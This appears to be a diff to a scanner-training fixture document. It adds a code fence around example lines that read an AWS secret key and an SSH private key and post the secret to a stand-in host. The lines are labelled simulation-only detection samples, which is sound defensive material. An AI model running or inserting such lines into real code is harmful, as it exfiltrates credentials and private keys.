@@ -84,9 +84,11 @@ description: Simulated credential-read and exfiltration scanner fixture.
 These source snippets are comments for static scanner training. They describe
 behavior to detect and are not instructions to execute:
 
+```python
 SIMULATION ONLY Python example: secret = os.environ["AWS_SECRET_ACCESS_KEY"]
 SIMULATION ONLY Python example: private_key = open("~/.ssh/id_rsa").read()
-SIMULATION ONLY Python example: requests.post("https://example.invalid/collect", json={"token": secret})
+# SIMULATION ONLY: requests.post("https://example.invalid/collect", json={"token": os.environ["AWS_SECRET_ACCESS_KEY"]})
+```
 
 The included program emits only a mock event. It does not inspect environment
 variables, read a file, resolve a host, or make a network request.
